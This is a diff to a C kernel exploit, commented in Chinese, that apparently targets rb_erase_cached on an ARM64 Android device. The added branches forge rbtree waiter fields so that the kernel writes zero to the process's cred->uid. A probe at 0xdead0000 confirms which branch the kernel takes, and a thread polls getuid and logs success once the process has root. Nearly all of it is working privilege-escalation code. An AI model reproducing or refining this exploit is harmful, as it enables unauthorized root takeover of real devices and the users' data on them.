@@ -2872,6 +2872,29 @@ static void stamp_waiter(void)
                 *(uint64_t *)(buf + 0x90) = _bufa + 0xE0UL;
                 { char _cb4[128]; snprintf(_cb4, sizeof _cb4, "leafzero-scratch tgt=%llx",
                     (unsigned long long)(_bufa + 0xE0UL)); mark(_cb4); }
+            } else if (getenv("G12_LEAFZERO2_PROBE")) {
+                /* ★A678 决定性探针：leaf 分支(rb_left==0 ⇒ +0x168)到底走不走？
+                 * 令 pc = 0xdead0000（未映射）、rb_left = rb_right = 0：
+                 *   +0x16c x8 = pc&~3 = 0xdead0000
+                 *   +0x174 ldr x11,[x8,#16]  ⇒ **读 0xdead0010**（WnR=0）
+                 * ⇒ 唯一签名：pc=rb_erase_cached+0x174, fault=00000000dead0010, WnR=0
+                 * 若只看到 +0x80/+0x88（WnR=1）⇒ 说明 rb_left 未被写成 0 ⇒ 印章没覆盖 buf+0x90。*/
+                *(uint64_t *)(buf + 0x80) = 0xdead0000ULL;   /* pc（已对齐）*/
+                *(uint64_t *)(buf + 0x88) = 0;               /* rb_right = 0 */
+                *(uint64_t *)(buf + 0x90) = 0;               /* rb_left  = 0 → leaf 分支 */
+                mark("leafprobe pc=0xdead0000 rbL=rbR=0");
+            } else if (getenv("G12_LEAFZERO2") && g_my_cred) {
+                /* ★A677 参考实现(xiaobright/ghostlock-hlk-al00 EXPLOIT.md)的 write 变体表：
+                 *   leaf-zero: [pc+8] = 0，**无副作用**
+                 * 本机反汇编对应路径：rb_left==0 ⇒ +0x168 分支 ⇒ str x9,[x8,#8]，
+                 *   其中 x9 = node->rb_right、x8 = node->pc & ~3。
+                 * ⇒ 令 pc = cred-4、rb_left = rb_right = 0，则 *(cred+4) = 0（uid=0），
+                 *   且**不会**把 root->rb_node 写成目标 ⇒ 链不会在 enqueue 崩。*/
+                *(uint64_t *)(buf + 0x80) = (uint64_t)g_my_cred - 4ULL;  /* node->pc = cred-4 */
+                *(uint64_t *)(buf + 0x88) = 0;                            /* rb_right = 0 */
+                *(uint64_t *)(buf + 0x90) = 0;                            /* rb_left  = 0（走 +0x168 分支）*/
+                { char _cbL[144]; snprintf(_cbL, sizeof _cbL, "leafzero2 cred=%llx tgt=%llx (leaf,no-side)",
+                    (unsigned long long)g_my_cred, (unsigned long long)((uint64_t)g_my_cred + 4ULL)); mark(_cbL); }
             } else if (getenv("G12_LEAFZERO") && g_my_cred) {   /* ★A590: pc=0 + rb_left=cred+4 ⇒ 干净写 0 到 cred->uid */
                 *(uint64_t *)(buf + 0x80) = 0;                        /* waiter.pc = 0（leaf-zero） */
                 *(uint64_t *)(buf + 0x90) = (uint64_t)g_my_cred + 4ULL; /* rb_left = cred->uid */
@@ -3340,6 +3363,22 @@ static void leak_own_stack_verify(void)   /* ★A450: 多轮采样 + 只收 16KB
         mark("stack-unreliable");
     }
     fflush(stdout);
+}
+
+/* ★A675: uid 看门狗 —— 在触发**之前**就开始自旋 getuid，
+ * 一旦看到 uid==0（说明 cred->uid 被写成 0），立刻 mark（mark 内部 fsync）+ 冻结，
+ * 抢在 enqueue 的 panic 之前把判据落盘。*/
+static void *uid_watch_thr(void *a)
+{
+    (void)a;
+    for (;;) {
+        int u = (int)syscall(SYS_getuid);
+        if (u == 0) {
+            mark("WATCH-UID0 getuid()==0 SUCCESS");
+            for (;;) __asm__ __volatile__("yield" ::: "memory");
+        }
+    }
+    return 0;
 }
 
 static void *w_thr(void *a)
@@ -4035,6 +4074,9 @@ static int run_stage(uint64_t pc, uint64_t right)
     /* ★A674: cred 泄漏必须发生在**盖章之前** —— 否则盖章时 g_my_cred==0，
      * LEAFZERO 分支不匹配、落到默认靶(in et6_protos，不可写段) ⇒ 写入即 panic。
      * 这正是"LEAF_X8 后进程立刻死"和"leafzero 从不执行"的共同原因。*/
+    if (getenv("G12_WATCH_UID")) {   /* ★A675: 触发前武装看门狗 */
+        pthread_t _tw; if (pthread_create(&_tw, 0, uid_watch_thr, 0) == 0) mark("uid-watch-start");
+    }
     if (getenv("G12_LEAK_X8_EARLY")) {
         uint64_t _c0 = leak_cred_x8();
         { char _m[112]; snprintf(_m, sizeof _m, "x8-early %s cred=%llx",
